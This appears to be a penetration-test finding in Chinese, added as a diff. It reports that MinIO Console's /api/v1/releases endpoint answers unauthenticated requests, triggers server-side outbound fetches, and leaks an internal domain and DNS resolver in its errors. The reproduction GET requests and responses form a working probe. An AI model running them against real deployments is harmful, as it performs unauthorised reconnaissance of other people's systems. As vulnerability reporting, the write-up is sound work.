@@ -1,0 +1,63 @@
+# MinIO Console /api/v1/releases：未认证驱动服务端外连 + 内部域名/DNS 回显
+
+## 前置
+- 目标为 MinIO Console（`/api/v1/*` REST 面；本实例由 nginx 443 反代 Console，S3 9000/9001 关闭）
+- 零 Cookie / 零 Authorization / 零账号
+- 执行机直连目标（`curl -sk --noproxy '*'`），串行、只读 GET
+- 目标容器具备出网能力（本实例有；无出网时错误形态不同，见"假阴性"）
+
+## 步骤
+
+### ① 接口是否存在 + 是否被身份闸拦截
+```
+GET /api/v1/releases HTTP/2
+Host: <target>
+```
+→ `HTTP/2 422`
+```json
+{"code":602,"message":"repo in query is required"}
+```
+进入 handler 的参数校验层，未返回 401/403。
+
+### ② 漏洞核心：带 repo 即触发服务端向硬编码上游发起 HTTPS 请求
+```
+GET /api/v1/releases?repo=minio/console HTTP/2
+Host: <target>
+```
+→ `HTTP/2 500`
+```json
+{"detailedMessage":"Get \"https://enterprise-updates.ic.min.dev/releases?current=&filter=&repo=minio%2Fconsole&search=\": dial tcp: lookup enterprise-updates.ic.min.dev on 127.0.0.11:53: no such host",
+ "message":"an error occurred, please try again"}
+```
+
+判据（三条同时）：
+- `detailedMessage` 中出现上游 URL 全貌（scheme + host + 完整 query）
+- 出现容器内 DNS 解析器 `127.0.0.11:53`（Docker 内嵌 DNS）
+- 出现内部服务域名 `enterprise-updates.ic.min.dev`
+
+### ③ 参数拼接位置验证
+```
+GET /api/v1/releases?repo=https://api.github.com/repos/minio/console/releases/latest
+```
+→ 500，`detailedMessage` 中为 `repo=https%3A%2F%2Fapi.github.com%2F...`
+证明 `repo` 被原样 URL 编码拼进上游**查询串**（不是路径、不是 host）。
+
+## 阴性对照（必做）
+同主机、无凭据：
+- `/api/v1/buckets` → 403 Access Denied
+- `/api/v1/users` → 403
+- `/api/v1/configs/export` → 403
+
+本接口 422→500 并驱动服务端出网 ⇒ 是该 handler 单独的身份校验缺失，不是全站开放。
+
+## 影响与边界
+- 认证缺失：未认证用户可驱动 Console 的服务端 HTTP 客户端（可用于确认出网能力 / 外部可达性）
+- 信息泄露：错误原文暴露内部服务域名与容器 DNS 解析器地址，可直接用于内网命名与编排环境画像
+- **未构成完整 SSRF**：上游前缀 `https://enterprise-updates.ic.min.dev/releases` 硬编码，仅 `repo/current/filter/search` 作为查询参数拼接，无法控制 host ⇒ 定级 medium
+- 未读取任何业务数据
+
+## 假阴性 / 坑
+- 走代理（未加 `--noproxy '*'`）常拿到被改写的响应或缓存，`detailedMessage` 消失 → 误判不存在
+- 目标无出网时可能返回其它错误（connection refused / timeout），但只要回显中出现上游 URL 与解析器地址，结论仍成立
+- 只打 `/api/v1/releases` 不带 `repo` 会停在 422，别据此判"接口不存在"
+- 不要把这条当"任意 URL SSRF"上报：host 不可控，只能证明非预期出网 + 信息泄露
